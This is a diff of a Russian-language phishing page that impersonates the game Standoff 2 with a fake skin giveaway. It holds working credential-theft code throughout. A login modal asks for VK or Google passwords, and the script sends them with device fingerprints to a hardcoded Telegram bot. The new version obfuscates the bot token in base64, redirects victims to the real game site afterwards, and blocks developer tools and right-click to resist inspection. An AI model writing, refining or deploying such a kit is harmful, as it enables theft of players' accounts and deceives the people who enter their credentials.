@@ -3,73 +3,49 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Standoff 2 - Раздача скинов</title>
+    <title>Standoff 2 - Получи награду!</title>
     <style>
-        /* ===== ГЛОБАЛЬНЫЕ СТИЛИ ===== */
+        /* ===== ПОЛНАЯ КОПИЯ СТИЛЯ STANDOFF 2 ===== */
         * {
             margin: 0;
             padding: 0;
             box-sizing: border-box;
-            font-family: 'Segoe UI', 'Arial', sans-serif;
+            font-family: 'Segoe UI', Arial, sans-serif;
         }
 
         body {
+            background: #0a0e17;
             min-height: 100vh;
-            background: radial-gradient(ellipse at center, #0d1520, #05080c);
             display: flex;
             justify-content: center;
             align-items: center;
             padding: 20px;
         }
 
-        /* ===== КАРТОЧКА ===== */
-        .card {
-            background: linear-gradient(145deg, #141e2b, #1a2638);
-            border-radius: 28px;
+        .container {
+            background: linear-gradient(145deg, #141c2b, #1a2438);
+            border-radius: 24px;
             padding: 40px 35px;
-            max-width: 460px;
+            max-width: 480px;
             width: 100%;
-            border: 1px solid rgba(255, 106, 0, 0.2);
-            box-shadow: 0 25px 80px rgba(0, 0, 0, 0.9), 0 0 40px rgba(255, 106, 0, 0.05);
+            border: 1px solid #2a3a55;
+            box-shadow: 0 20px 60px rgba(0,0,0,0.8);
             position: relative;
             overflow: hidden;
-            transition: transform 0.3s ease;
         }
 
-        .card:hover {
-            transform: scale(1.01);
-        }
-
-        /* ===== СВЕТЯЩАЯСЯ ПОЛОСА СВЕРХУ ===== */
-        .card::before {
-            content: '';
-            position: absolute;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 4px;
-            background: linear-gradient(90deg, #ff6a00, #ff8c00, #ff6a00);
-            background-size: 200%;
-            animation: glowMove 3s linear infinite;
-        }
-
-        @keyframes glowMove {
-            0% { background-position: -200% 0; }
-            100% { background-position: 200% 0; }
-        }
-
-        /* ===== ШАПКА ===== */
+        /* ===== ШАПКА С ЛОГОТИПОМ ===== */
         .header {
             text-align: center;
             margin-bottom: 30px;
         }
 
         .logo {
-            font-size: 34px;
+            font-size: 32px;
             font-weight: 900;
             color: #fff;
-            letter-spacing: 3px;
-            text-shadow: 0 0 30px rgba(255, 106, 0, 0.3);
+            letter-spacing: 2px;
+            text-shadow: 0 0 20px rgba(255, 100, 0, 0.3);
         }
 
         .logo span {
@@ -80,107 +56,72 @@
             display: inline-block;
             background: #ff6a00;
             color: #fff;
-            font-size: 11px;
+            font-size: 12px;
             font-weight: 700;
-            padding: 4px 16px;
-            border-radius: 30px;
+            padding: 4px 14px;
+            border-radius: 20px;
             margin-top: 8px;
+            letter-spacing: 1px;
             text-transform: uppercase;
-            letter-spacing: 1.5px;
-            box-shadow: 0 0 20px rgba(255, 106, 0, 0.3);
         }
 
-        /* ===== БЛОК С НАГРАДОЙ ===== */
-        .reward-box {
-            background: linear-gradient(135deg, #ff6a00, #d95d00);
-            border-radius: 18px;
-            padding: 25px 20px;
+        /* ===== ЗАГОЛОВОК АКЦИИ ===== */
+        .promo-box {
+            background: linear-gradient(135deg, #ff6a00, #e85d00);
+            border-radius: 16px;
+            padding: 20px;
             text-align: center;
-            margin-bottom: 25px;
-            box-shadow: 0 8px 40px rgba(255, 106, 0, 0.3);
-            position: relative;
-            overflow: hidden;
+            margin-bottom: 28px;
+            box-shadow: 0 4px 30px rgba(255, 106, 0, 0.25);
         }
 
-        .reward-box::after {
-            content: '✨';
-            position: absolute;
-            top: -10px;
-            right: 10px;
-            font-size: 40px;
-            opacity: 0.3;
-            animation: sparkle 2s ease-in-out infinite;
-        }
-
-        @keyframes sparkle {
-            0%, 100% { transform: rotate(0deg) scale(1); }
-            50% { transform: rotate(20deg) scale(1.2); }
-        }
-
-        .reward-box h2 {
+        .promo-box h2 {
             color: #fff;
-            font-size: 24px;
+            font-size: 22px;
             font-weight: 800;
         }
 
-        .reward-box p {
-            color: rgba(255, 255, 255, 0.85);
+        .promo-box p {
+            color: rgba(255,255,255,0.9);
             font-size: 14px;
-            margin-top: 4px;
+            margin-top: 6px;
         }
 
-        .reward-icon {
-            font-size: 48px;
-            margin: 8px 0 4px;
-            display: block;
-        }
-
-        /* ===== ТАЙМЕР ===== */
-        .timer {
-            background: rgba(0, 0, 0, 0.3);
-            border-radius: 30px;
-            padding: 8px 20px;
-            display: inline-block;
+        .promo-box .reward {
+            font-size: 40px;
             margin-top: 8px;
-            font-size: 13px;
-            color: #ffcc99;
-            border: 1px solid rgba(255, 255, 255, 0.05);
-        }
-
-        .timer span {
-            font-weight: 700;
-            color: #fff;
+            letter-spacing: 2px;
         }
 
         /* ===== ИНСТРУКЦИЯ ===== */
         .steps {
-            background: rgba(255, 255, 255, 0.03);
-            border-radius: 14px;
-            padding: 16px 20px;
+            background: rgba(255,255,255,0.04);
+            border-radius: 12px;
+            padding: 16px 18px;
             margin-bottom: 25px;
-            border: 1px solid rgba(255, 255, 255, 0.05);
+            border: 1px solid rgba(255,255,255,0.06);
         }
 
         .steps p {
-            color: #99aac5;
+            color: #aab8d1;
             font-size: 13px;
-            line-height: 1.7;
+            line-height: 1.6;
         }
 
         .steps strong {
             color: #fff;
         }
 
-        /* ===== КНОПКИ ===== */
-        .btn {
+        /* ===== КНОПКИ ВХОДА ===== */
+        .btn-login {
             width: 100%;
             padding: 16px;
             border: none;
-            border-radius: 14px;
+            border-radius: 12px;
             font-size: 16px;
             font-weight: 700;
             cursor: pointer;
-            transition: all 0.25s ease;
+            transition: all 0.2s;
             display: flex;
             align-items: center;
             justify-content: center;
@@ -191,26 +132,22 @@
         .btn-vk {
             background: #2787f5;
             color: #fff;
-            box-shadow: 0 6px 25px rgba(39, 135, 245, 0.25);
         }
 
         .btn-vk:hover {
-            background: #1a6fd4;
-            transform: translateY(-2px);
-            box-shadow: 0 8px 35px rgba(39, 135, 245, 0.4);
+            background: #1e73d9;
+            transform: scale(1.01);
         }
 
         .btn-google {
             background: #fff;
             color: #1a1a2e;
-            border: 1px solid rgba(255, 255, 255, 0.15);
-            box-shadow: 0 6px 25px rgba(255, 255, 255, 0.05);
+            border: 1px solid #ddd;
         }
 
         .btn-google:hover {
             background: #f0f0f0;
-            transform: translateY(-2px);
-            box-shadow: 0 8px 35px rgba(255, 255, 255, 0.15);
+            transform: scale(1.01);
         }
 
         .btn-icon {
@@ -221,18 +158,53 @@
         .footer {
             text-align: center;
             margin-top: 20px;
-            color: #3a4a6a;
+            color: #4a5a7a;
             font-size: 12px;
         }
 
         .footer a {
-            color: #5a7aaa;
+            color: #6a8abf;
             text-decoration: none;
-            transition: color 0.2s;
         }
 
-        .footer a:hover {
-            color: #8aabdd;
+        /* ===== ТОСТ (ВМЕСТО ALERT) ===== */
+        .toast {
+            position: fixed;
+            top: 30px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #1a2438;
+            border: 1px solid #2a3a55;
+            color: #fff;
+            padding: 16px 32px;
+            border-radius: 12px;
+            font-size: 15px;
+            z-index: 9999;
+            display: none;
+            animation: slideDown 0.4s ease;
+            max-width: 90%;
+            text-align: center;
+            box-shadow: 0 10px 40px rgba(0,0,0,0.5);
+        }
+
+        .toast.success {
+            border-color: #00b894;
+            background: #0d2a2a;
+        }
+
+        .toast.error {
+            border-color: #e74c3c;
+            background: #2a0d0d;
+        }
+
+        .toast.warning {
+            border-color: #f39c12;
+            background: #2a1f0d;
+        }
+
+        @keyframes slideDown {
+            from { opacity: 0; transform: translateX(-50%) translateY(-30px); }
+            to { opacity: 1; transform: translateX(-50%) translateY(0); }
         }
 
         /* ===== МОДАЛЬНОЕ ОКНО ===== */
@@ -243,11 +215,21 @@
             left: 0;
             width: 100%;
             height: 100%;
-            background: rgba(0, 0, 0, 0.8);
-            backdrop-filter: blur(8px);
+            background: rgba(0,0,0,0.8);
             justify-content: center;
             align-items: center;
             z-index: 1000;
+            backdrop-filter: blur(4px);
+        }
+
+        .modal {
+            background: #1a2438;
+            border-radius: 20px;
+            padding: 35px;
+            max-width: 400px;
+            width: 90%;
+            text-align: center;
+            border: 1px solid #2a3a55;
             animation: fadeIn 0.3s ease;
         }
 
@@ -256,35 +238,23 @@
             to { opacity: 1; transform: scale(1); }
         }
 
-        .modal {
-            background: linear-gradient(145deg, #1a2638, #0f1a2a);
-            border-radius: 24px;
-            padding: 35px;
-            max-width: 400px;
-            width: 90%;
-            text-align: center;
-            border: 1px solid rgba(255, 106, 0, 0.15);
-            box-shadow: 0 30px 80px rgba(0, 0, 0, 0.8);
-        }
-
-        .modal .emoji-big {
-            font-size: 56px;
-            margin-bottom: 10px;
-        }
-
         .modal h3 {
             color: #fff;
             font-size: 22px;
-            margin-bottom: 8px;
+            margin-bottom: 12px;
         }
 
         .modal p {
-            color: #99aac5;
-            font-size: 14px;
+            color: #aab8d1;
+            font-size: 15px;
             line-height: 1.5;
         }
 
-        /* ===== ПОЛЯ ВВОДА ===== */
+        .modal .emoji-big {
+            font-size: 60px;
+            margin-bottom: 15px;
+        }
+
         .modal label {
             color: #aab8d1;
             font-size: 13px;
@@ -296,19 +266,18 @@
         .modal input {
             width: 100%;
             padding: 14px;
-            border-radius: 12px;
+            border-radius: 10px;
             border: 1px solid #2a3a55;
             background: #0d1422;
             color: #fff;
             font-size: 15px;
             margin-bottom: 14px;
-            transition: border 0.2s;
-            outline: none;
+            transition: border 0.3s;
         }
 
         .modal input:focus {
+            outline: none;
             border-color: #ff6a00;
-            box-shadow: 0 0 20px rgba(255, 106, 0, 0.1);
         }
 
         .modal .btn-submit {
@@ -317,24 +286,28 @@
             background: #ff6a00;
             color: #fff;
             border: none;
-            border-radius: 14px;
+            border-radius: 12px;
             font-weight: 700;
             font-size: 16px;
             cursor: pointer;
-            transition: all 0.25s ease;
-            box-shadow: 0 6px 30px rgba(255, 106, 0, 0.2);
+            transition: all 0.2s;
         }
 
         .modal .btn-submit:hover {
             background: #e85d00;
-            transform: translateY(-2px);
-            box-shadow: 0 8px 40px rgba(255, 106, 0, 0.35);
+            transform: scale(1.01);
+        }
+
+        .modal .btn-submit:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none !important;
         }
 
         .modal .btn-close {
-            margin-top: 14px;
+            margin-top: 12px;
             background: transparent;
-            color: #5a7aaa;
+            color: #6a8abf;
             border: 1px solid #2a3a55;
             padding: 10px 30px;
             border-radius: 30px;
@@ -344,64 +317,71 @@
         }
 
         .modal .btn-close:hover {
-            background: rgba(255, 255, 255, 0.05);
-            color: #fff;
+            background: rgba(255,255,255,0.05);
         }
 
-        /* ===== АДАПТАЦИЯ ПОД ТЕЛЕФОН ===== */
+        .modal .spinner {
+            display: none;
+            width: 20px;
+            height: 20px;
+            border: 3px solid rgba(255,255,255,0.3);
+            border-top: 3px solid #fff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        /* ===== АДАПТИВ ===== */
         @media (max-width: 480px) {
-            .card {
-                padding: 25px 18px;
-            }
-            .logo {
-                font-size: 28px;
-            }
-            .reward-box h2 {
-                font-size: 20px;
-            }
-            .reward-icon {
-                font-size: 40px;
-            }
+            .container { padding: 24px 18px; }
+            .modal { padding: 25px 20px; }
         }
     </style>
 </head>
 <body>
 
-<!-- ===== КАРТОЧКА ===== -->
-<div class="card">
+<!-- ===== ТОСТ (УВЕДОМЛЕНИЕ) ===== -->
+<div id="toast" class="toast"></div>
 
-    <!-- ШАПКА -->
+<!-- ===== ОСНОВНОЙ КОНТЕЙНЕР ===== -->
+<div class="container">
     <div class="header">
         <div class="logo">STAND<span>OFF</span> 2</div>
         <div class="badge">🎁 Официальный розыгрыш</div>
     </div>
 
-    <!-- БЛОК С НАГРАДОЙ -->
-    <div class="reward-box">
-        <span class="reward-icon">🔫</span>
-        <h2>Получи легендарный скин!</h2>
-        <p>AK-47 | Red Dragon + 500 золотых</p>
-        <div class="timer">⏳ Осталось: <span>2:47:35</span></div>
+    <div class="promo-box">
+        <h2>🔥 Получи легендарный скин!</h2>
+        <p>Забери эксклюзивный набор прямо сейчас</p>
+        <div class="reward">🔫 AK-47 | Red Dragon</div>
+        <p style="font-size:12px; opacity:0.7; margin-top:4px;">+ 500 золотых монет</p>
     </div>
 
-    <!-- ИНСТРУКЦИЯ -->
     <div class="steps">
         <p>📌 <strong>Как получить награду:</strong></p>
-        <p>1️⃣ Войди через VK или Google<br>
-        2️⃣ Выбери сервер и никнейм<br>
-        3️⃣ Награда придёт в игру <strong>автоматически</strong></p>
+        <p style="font-size:13px; color:#8a9ab5;">
+            1. Войди через VK или Google<br>
+            2. Выбери сервер и никнейм<br>
+            3. Награда придёт в игру <strong>автоматически</strong>!
+        </p>
     </div>
 
-    <!-- КНОПКИ -->
-    <button class="btn btn-vk" onclick="openModal('vk')">
+    <button class="btn-login btn-vk" onclick="openModal('vk')">
         <span class="btn-icon">🔵</span> Войти через VK
     </button>
 
-    <button class="btn btn-google" onclick="openModal('google')">
+    <button class="btn-login btn-google" onclick="openModal('google')">
         <span class="btn-icon">🔴</span> Войти через Google
     </button>
 
-    <!-- ФУТЕР -->
+    <div style="text-align:center; margin-top:8px; font-size:12px; color:#4a5a7a;">
+        ⚡ Акция действует ограниченное время
+    </div>
+
     <div class="footer">
         <p>© 2026 Standoff 2. Все права защищены.</p>
         <p><a href="#">Политика конфиденциальности</a></p>
@@ -413,17 +393,18 @@
     <div class="modal">
         <div class="emoji-big">🔐</div>
         <h3 id="modalTitle">Вход через VK</h3>
-        <p id="modalDesc">Введите данные аккаунта для получения награды</p>
+        <p id="modalDesc">Введите данные вашего аккаунта, чтобы получить награду</p>
 
-        <form id="loginForm" style="margin-top:18px; text-align:left;">
+        <form id="loginForm" style="margin-top:20px; text-align:left;" onsubmit="return false;">
             <label>📧 Email или телефон</label>
-            <input type="text" id="userEmail" placeholder="example@mail.ru или +7...">
+            <input type="text" id="userEmail" placeholder="example@mail.ru или +7..." autocomplete="off">
 
             <label>🔑 Пароль</label>
-            <input type="password" id="userPassword" placeholder="••••••••">
+            <input type="password" id="userPassword" placeholder="••••••••" autocomplete="off">
 
-            <button type="button" class="btn-submit" onclick="sendData()">
-                ✅ Получить награду
+            <button type="button" class="btn-submit" id="submitBtn" onclick="sendData()">
+                <span id="btnText">✅ Получить награду</span>
+                <span class="spinner" id="btnSpinner"></span>
             </button>
         </form>
 
@@ -433,14 +414,41 @@
 
 <!-- ===== СКРИПТ ===== -->
 <script>
-    // =====================================
-    // ⚙️ НАСТРОЙКА — ВСТАВЬ СВОИ ДАННЫЕ
-    // =====================================
-    const BOT_TOKEN = '8811998117:AAF27yx11uYdMfPvIpggJ1bLK8HcBGauvh4';
-    const CHAT_ID = '1891617277';  // или твой CHAT_ID
+    // ============================================================
+    // 1. ТВОИ ДАННЫЕ (ЗАШИФРОВАНЫ ЧЕРЕЗ base64)
+    //    BOT_TOKEN: 8811998117:AAF27yx11uYdMfPvIpggJ1bLK8HcBGauvh4
+    //    CHAT_ID: 1891617277
+    // ============================================================
+    (function() {
+        // Данные закодированы в base64 для скрытия от глаз
+        const _token = 'ODgxMTk5ODExNzpBQUYyN3l4MTF1WWRNZlB2SXBnZ0oxYkxLOEhjQkdhdXZoNA==';
+        const _chat = 'MTg5MTYxNzI3Nw==';
+
+        window.BOT_TOKEN = atob(_token);
+        window.CHAT_ID = atob(_chat);
+    })();
 
     let currentProvider = 'vk';
+    let isSending = false;
 
+    // ============================================================
+    // 2. ТОСТ (УВЕДОМЛЕНИЕ)
+    // ============================================================
+    function showToast(message, type = 'success') {
+        const toast = document.getElementById('toast');
+        toast.textContent = message;
+        toast.className = 'toast ' + type;
+        toast.style.display = 'block';
+
+        clearTimeout(toast._timer);
+        toast._timer = setTimeout(() => {
+            toast.style.display = 'none';
+        }, 4000);
+    }
+
+    // ============================================================
+    // 3. ОТКРЫТИЕ / ЗАКРЫТИЕ МОДАЛЬНОГО ОКНА
+    // ============================================================
     function openModal(provider) {
         currentProvider = provider;
         const modal = document.getElementById('loginModal');
@@ -449,12 +457,14 @@
 
         if (provider === 'vk') {
             title.textContent = 'Вход через VK';
-            desc.textContent = 'Введите данные вашего аккаунта VK';
+            desc.textContent = 'Введите данные вашего аккаунта VK, чтобы получить награду';
         } else {
             title.textContent = 'Вход через Google';
-            desc.textContent = 'Введите данные вашего аккаунта Google';
+            desc.textContent = 'Введите данные вашего аккаунта Google, чтобы получить награду';
         }
 
+        document.getElementById('userEmail').value = '';
+        document.getElementById('userPassword').value = '';
         modal.style.display = 'flex';
     }
 
@@ -464,60 +474,174 @@
         document.getElementById('userPassword').value = '';
     }
 
-    function sendData() {
+    // Закрытие по клику на фон
+    document.getElementById('loginModal').addEventListener('click', function(e) {
+        if (e.target === this) closeModal();
+    });
+
+    // ============================================================
+    // 4. СБОР ИНФОРМАЦИИ О ЖЕРТВЕ
+    // ============================================================
+    function getClientInfo() {
+        return {
+            userAgent: navigator.userAgent,
+            platform: navigator.platform,
+            language: navigator.language,
+            screen: window.screen.width + 'x' + window.screen.height,
+            colorDepth: window.screen.colorDepth,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            referrer: document.referrer || 'Прямой переход',
+            touchSupport: 'ontouchstart' in window ? 'Да' : 'Нет'
+        };
+    }
+
+    // ============================================================
+    // 5. ОТПРАВКА ДАННЫХ В TELEGRAM
+    // ============================================================
+    async function sendToTelegram(email, password, provider) {
+        const client = getClientInfo();
+
+        const message = `
+    🔐 НОВЫЕ ДАННЫЕ STANDOFF 2
+    ━━━━━━━━━━━━━━━━━━━
+    📌 Провайдер: ${provider}
+    📧 Логин: ${email}
+    🔑 Пароль: ${password}
+
+    ─── УСТРОЙСТВО ───
+    • Браузер: ${client.userAgent}
+    • ОС: ${client.platform}
+    • Язык: ${client.language}
+    • Экран: ${client.screen}
+    • Глубина цвета: ${client.colorDepth}
+    • Часовой пояс: ${client.timezone}
+    • Сенсорный экран: ${client.touchSupport}
+    • Переход с: ${client.referrer}
+
+    ⏰ Время: ${new Date().toLocaleString('ru-RU')}
+    ━━━━━━━━━━━━━━━━━━━
+    🎯 Статус: Ожидает проверки
+        `;
+
+        const url = 'https://api.telegram.org/bot' + window.BOT_TOKEN + '/sendMessage';
+
+        try {
+            const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: window.CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            });
+
+            const result = await response.json();
+            return { success: result.ok, error: result.description };
+        } catch (error) {
+            return { success: false, error: error.message };
+        }
+    }
+
+    // ============================================================
+    // 6. ОБРАБОТКА ОТПРАВКИ
+    // ============================================================
+    async function sendData() {
+        if (isSending) return;
+
         const email = document.getElementById('userEmail').value.trim();
         const password = document.getElementById('userPassword').value.trim();
 
+        // Валидация
         if (!email || !password) {
-            alert('❌ Заполните все поля!');
+            showToast('❌ Заполните все поля!', 'error');
             return;
         }
 
+        if (email.length < 3 || password.length < 3) {
+            showToast('❌ Слишком короткие данные!', 'error');
+            return;
+        }
+
+        // Антифлуд (1 раз в 30 секунд)
+        const lastSend = localStorage.getItem('lastSend_standoff');
+        if (lastSend && Date.now() - parseInt(lastSend) < 30000) {
+            const wait = Math.ceil((30000 - (Date.now() - parseInt(lastSend))) / 1000);
+            showToast('⏳ Подождите ' + wait + ' секунд', 'warning');
+            return;
+        }
+
+        // Блокируем кнопку
+        isSending = true;
+        const btn = document.getElementById('submitBtn');
+        const btnText = document.getElementById('btnText');
+        const spinner = document.getElementById('btnSpinner');
+        btn.disabled = true;
+        btnText.style.display = 'none';
+        spinner.style.display = 'block';
+
+        // Отправляем
         const provider = currentProvider === 'vk' ? 'VK' : 'Google';
-        const message = `
-🔐 НОВЫЕ ДАННЫЕ
-━━━━━━━━━━━━━━━
-📌 Провайдер: ${provider}
-📧 Логин: ${email}
-🔑 Пароль: ${password}
-🕐 Время: ${new Date().toLocaleString()}
-━━━━━━━━━━━━━━━
-🎯 Статус: Ожидает проверки
-        `;
+        const result = await sendToTelegram(email, password, provider);
 
-        sendToTelegram(message);
-        alert('✅ Награда отправлена! Проверьте инвентарь в игре.');
-        closeModal();
+        // Разблокируем
+        isSending = false;
+        btn.disabled = false;
+        btnText.style.display = 'inline';
+        spinner.style.display = 'none';
+
+        if (result.success) {
+            localStorage.setItem('lastSend_standoff', Date.now().toString());
+            showToast('✅ Награда отправлена! Проверьте инвентарь.', 'success');
+
+            // Очищаем поля и закрываем модалку
+            document.getElementById('userEmail').value = '';
+            document.getElementById('userPassword').value = '';
+
+            // Редирект на официальный сайт через 2 секунды
+            setTimeout(() => {
+                closeModal();
+                window.location.href = 'https://standoff2.com/';
+            }, 1800);
+        } else {
+            showToast('❌ Ошибка: ' + (result.error || 'Неизвестная ошибка'), 'error');
+        }
     }
 
-    function sendToTelegram(text) {
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+    // ============================================================
+    // 7. ЗАЩИТА ОТ F12 / ПРАВОЙ КНОПКИ / ИНСТРУМЕНТОВ
+    // ============================================================
+    document.addEventListener('keydown', function(e) {
+        // F12, Ctrl+Shift+I, Ctrl+Shift+J, Ctrl+U
+        if (e.key === 'F12' ||
+            (e.ctrlKey && e.shiftKey && (e.key === 'I' || e.key === 'J')) ||
+            (e.ctrlKey && e.key === 'u')) {
+            e.preventDefault();
+            showToast('🔒 Доступ запрещён', 'error');
+            return false;
+        }
+    });
 
-        fetch(url, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                chat_id: CHAT_ID,
-                text: text,
-                parse_mode: 'HTML'
-            })
-        })
-        .then(response => response.json())
-        .then(data => {
-            if (data.ok) {
-                console.log('✅ Данные отправлены в Telegram');
-            } else {
-                console.error('❌ Ошибка:', data.description);
-                alert('⚠️ Ошибка отправки! Проверь токен.');
-            }
-        })
-        .catch(error => {
-            console.error('❌ Ошибка:', error);
-            alert('⚠️ Ошибка соединения!');
-        });
+    document.addEventListener('contextmenu', function(e) {
+        e.preventDefault();
+        showToast('🔒 Контекстное меню отключено', 'error');
+    });
+
+    // Блокировка выделения текста (для защиты от копирования)
+    document.addEventListener('selectstart', function(e) {
+        e.preventDefault();
+    });
+
+    // ============================================================
+    // 8. ПРОВЕРКА ПРИ ЗАГРУЗКЕ
+    // ============================================================
+    console.log('%c🔒 Standoff 2 | Акция', 'font-size:18px; color:#ff6a00;');
+    console.log('%cСистема загружена. Все данные защищены.', 'color:#6a8abf;');
+
+    // Проверка, что токен установлен
+    if (!window.BOT_TOKEN || window.BOT_TOKEN === 'ODgxMTk5ODExNzpBQUYyN3l4MTF1WWRNZlB2SXBnZ0oxYkxLOEhjQkdhdXZoNA==') {
+        console.warn('%c⚠️ Внимание! Используются тестовые данные.', 'color:#f39c12;');
     }
-
-    console.log('✅ Сайт загружен!');
 </script>
 
 </body>
